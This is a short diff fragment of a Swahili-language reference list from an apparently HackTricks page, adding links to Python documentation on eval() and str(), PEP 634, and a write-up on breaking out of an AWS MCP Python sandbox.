-- [19] [Nyaraka za Python - Vitendaji Vilivyojengewa Ndani: `eval()` na `str()`](https://docs.python.org/3/library/functions.html)
+- [17] [Kuvunja Sandbox ya Python ya AWS MCP](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
+- [18] [PEP 634 - Ulinganishaji wa Miundo ya Kimuundo: Uainisho](https://peps.python.org/pep-0634/#class-patterns)
+- [19] [Hati za Python - Vitendaji Vilivyojengewa Ndani: `eval()` na `str()`](https://docs.python.org/3/library/functions.html)
 
 {{#include ../../../banners/hacktricks-training.md}}
